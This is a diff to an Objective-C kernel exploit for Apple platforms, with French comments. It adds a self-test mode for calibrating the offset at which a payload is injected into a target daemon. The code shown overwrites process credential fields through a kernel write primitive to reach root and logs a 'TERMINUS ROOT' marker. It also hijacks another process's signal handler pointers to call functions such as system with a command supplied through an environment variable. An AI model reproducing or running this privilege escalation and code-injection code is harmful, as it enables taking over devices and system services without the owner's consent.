@@ -9,6 +9,7 @@
 #import <stdlib.h>
 #import <string.h>
 #import <sys/sysctl.h>
+#import <sys/types.h>
 #import <unistd.h>
 #import <fcntl.h>
 #import <errno.h>
@@ -108,6 +109,28 @@ static void v222Probe(void *a0)
         }
     }
     for (;;) { pause(); }
+}
+
+// v248 : sonde pour le test d'offset.  Lit 6 qwords autour de x0 et boucle.
+static volatile int sSelfTestProbeHit = 0;
+static volatile uint64_t sSelfTestX0 = 0, sSelfTestSP = 0;
+static volatile uint64_t sSelfTestQ[6];
+
+__attribute__((noinline, used))
+static void selftest_probe_v248(void *a0) {
+    uint64_t x = (uint64_t)(uintptr_t)a0;
+    sSelfTestX0 = x;
+    uint64_t sp;
+    __asm__ volatile("mov %0, sp" : "=r"(sp));
+    sSelfTestSP = sp;
+    sSelfTestQ[0] = *(volatile uint64_t *)(x - 16);
+    sSelfTestQ[1] = *(volatile uint64_t *)(x - 8);
+    sSelfTestQ[2] = *(volatile uint64_t *)(x);
+    sSelfTestQ[3] = *(volatile uint64_t *)(x + 8);
+    sSelfTestQ[4] = *(volatile uint64_t *)(x + 16);
+    sSelfTestQ[5] = *(volatile uint64_t *)(x + 24);
+    sSelfTestProbeHit = 1;
+    for (;;) pause();
 }
 
 // Fil d'aide : bloque SIGHUP + SIGUSR1 + SIGWINCH (masque 0x28000001,
@@ -2111,13 +2134,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
         // v244 : le fil d'auto-test, bloque dans read() sur un tube.  Il n'est
         // cree que si KRW_SELFTEST est defini.
-        if (getenv("KRW_SELFTEST")) {
+        {
+        const char *_te = getenv("KRW_TRAMP");
+        if (getenv("KRW_SELFTEST") ||
+            (_te && strcmp(_te, "selftest") == 0)) {
             if (pipe(sPipe) == 0) {
                 pthread_t th;
                 if (pthread_create(&th, NULL, terminus_fil_attente, NULL) == 0) {
                     for (int i = 0; i < 50 && !sFilPret; i++) usleep(100000);
                 }
             }
+        }
         }
 
         // ===== S42 (v228) : armement de la cible, 20 chargements ANE =====
@@ -2213,6 +2240,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // le daemon.  Aucun bac a sable ne bloque _exit (SYS_exit).
             BOOL trampExit = (strcmp(trampName, "_exit") == 0);
             BOOL trampUid0 = (strcmp(trampName, "uid0") == 0);
+            BOOL trampSelftest = (strcmp(trampName, "selftest") == 0);
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
                 ? [NSString stringWithUTF8String:cmdEnv]
@@ -2350,7 +2378,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 1) la cible ----------
             const char *pidEnv = getenv("KRW_TARGET_PID");
             const char *nameEnv = getenv("KRW_TARGET_NAME");
-            int tpid = trampUid0 ? getpid()
+            int tpid = (trampUid0 || trampSelftest) ? getpid()
                 : (pidEnv ? atoi(pidEnv)
                     : (getenv("KRW_SELFTEST") ? getpid() : 110));
             if (nameEnv && nameEnv[0]) {
@@ -2443,7 +2471,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
                 int w1 = -1, w2 = -1;
                 if (safe(uc)) {
-                    w1 = sW(uc + 0x18, 0); s42++;
+                    // v248 : utiliser une valeur composée (RUID << 32 | 0) pour
+                    // eviter le residu ANE 0x271d4.
+                    uint64_t valUid = ((uint64_t)curRuid << 32);
+                    w1 = sW(uc + 0x18, valUid); s42++;
                     uint32_t svKeep = (uint32_t)(svPair >> 32);
                     uint64_t svNew  = (uint64_t)svKeep << 32;
                     w2 = sW(uc + 0x20, svNew); s42++;
@@ -2457,8 +2488,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_UID0_APRES w18=%d w20=%d readback=%#llx "
-                    @"getuid=%d geteuid=%d ops=%d",
-                    w1, w2, chk, nowUid, nowEuid, s42]];
+                    @"getuid=%u geteuid=%u ops=%d",
+                    w1, w2, chk, (unsigned int)nowUid, (unsigned int)nowEuid, s42]];
 
                 if (nowUid == 0 || nowEuid == 0) {
                     int fd = open("/var/tmp/T_uid0",
@@ -2466,8 +2497,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     if (fd >= 0) {
                         char buf[128];
                         int n = snprintf(buf, sizeof(buf),
-                            "=== TERMINUS ROOT ===\nuid=%d euid=%d pid=%d\n",
-                            nowUid, nowEuid, getpid());
+                            "=== TERMINUS ROOT ===\nuid=%u euid=%u pid=%d\n",
+                            (unsigned int)nowUid, (unsigned int)nowEuid, getpid());
                         if (n > 0) write(fd, buf, (size_t)n);
                         close(fd);
                     }
@@ -2754,7 +2785,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // s'est pas reveille depuis le dernier run.
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
-            void *sy = dlsym(RTLD_DEFAULT, trampName);
+            void *sy = trampSelftest
+                ? (void *)&selftest_probe_v248
+                : dlsym(RTLD_DEFAULT, trampName);
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
             if (canInject) {
@@ -2838,10 +2871,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // l'adresse passee dans x0 (frameSP + 0x1c0), que le noyau copie
             // q[0] vers ns+0 (mesure du fork) ou l'etat entier (en-tete
             // compris) vers ns+0.
-            const char *cmd = cmdPath.fileSystemRepresentation;
+            static const char kV248Mark[] = "V248_OFFSET_OK!";
+            const char *cmd = trampSelftest
+                ? kV248Mark : cmdPath.fileSystemRepresentation;
             size_t cmdLen = strlen(cmd);
             int nq = (int)((cmdLen + 1 + 7) / 8);
             if (trampExit) { nq = 0; nCopies = 0; }
+            else if (trampSelftest) { nq = 2; nCopies = 1; }
             else if (nq > 11) nq = 11;      // 88 octets : x[18..28]
             uint64_t payload[32];
             memset(payload, 0, sizeof(payload));
@@ -2878,7 +2914,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     @"S42_REVEIL notify_post=%u", nPost]];
                 // v244 : en auto-test, le reveil est notre ecriture dans
                 // le tube : le fil d'auto-test se reveille de read().
-                if (getenv("KRW_SELFTEST") && sPipe[1] >= 0) {
+                if ((getenv("KRW_SELFTEST") || trampSelftest) &&
+                    sPipe[1] >= 0) {
                     ssize_t nw = write(sPipe[1], "x", 1);
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S44_REVEIL tube=%zd", nw]];
@@ -2948,7 +2985,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"S42_WAKE_FIN posts=%u livre=%d ops=%d", wakePosts,
                 delivered, s42]];
             // v244 : le resultat de l'auto-test
-            if (getenv("KRW_SELFTEST")) {
+            if (getenv("KRW_SELFTEST") && !trampSelftest) {
                 for (int i = 0; i < 50 && !gCaptureDone; i++) {
                     usleep(100000);
                 }
@@ -2958,11 +2995,42 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     gCaptureDone, gCaptureX0, gCapture, gCapture + 32,
                     gCapture + 64]];
             }
+            // v248 : resultat du test d'offset
+            if (trampSelftest) {
+                for (int i = 0; i < 100 && !sSelfTestProbeHit; i++)
+                    usleep(100000);
+                uint64_t marker = 0;
+                memcpy(&marker, kV248Mark, 8);
+                int foundAt = -1;
+                for (int i = 0; i < 6; i++) {
+                    if (sSelfTestQ[i] == marker) { foundAt = i; break; }
+                }
+                const char *lbl[] = {"-16","-8","0","+8","+16","+24"};
+                NSString *correctOff = @"?";
+                if (foundAt == 2) correctOff = @"0x120 (actuel)";
+                else if (foundAt == 4) correctOff = @"0x130 (+0x10)";
+                else if (foundAt == 0) correctOff = @"0x110 (-0x10)";
+                else if (foundAt == 3) correctOff = @"0x128 (+0x8)";
+                else if (foundAt == 5) correctOff = @"0x138 (+0x18)";
+                else if (foundAt == 1) correctOff = @"0x118 (-0x8)";
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"V248_OFFSET hit=%d x0=%#llx sp=%#llx "
+                    @"delta=%#llx marker_at=%s correct=%@ "
+                    @"[-16]=%#llx [-8]=%#llx [0]=%#llx "
+                    @"[+8]=%#llx [+16]=%#llx [+24]=%#llx",
+                    sSelfTestProbeHit, sSelfTestX0, sSelfTestSP,
+                    sSelfTestX0 - sSelfTestSP,
+                    foundAt >= 0 ? lbl[foundAt] : "ABSENT",
+                    correctOff,
+                    sSelfTestQ[0], sSelfTestQ[1], sSelfTestQ[2],
+                    sSelfTestQ[3], sSelfTestQ[4], sSelfTestQ[5]]];
+                ok = NO;
+            }
             // ---------- 8) la restauration ----------
             // v244 : le run v243 a montre que laisser le daemon arme le fait
             // tomber : une livraison ulterieure utilise une adresse de cadre
             // perimee.  On remet les champs dans leur etat d'origine.
-            if (!trampExit && ok && dp && safe(dp) && bU != 0 && bTh != 0) {
+            if (!trampExit && !trampSelftest && ok && dp && safe(dp) && bU != 0 && bTh != 0) {
                 int rW = 0;
                 if (sW(actAddr, 0) == KRWStatusOK) rW++;
                 if (sW(trampAddr, 0) == KRWStatusOK) rW++;
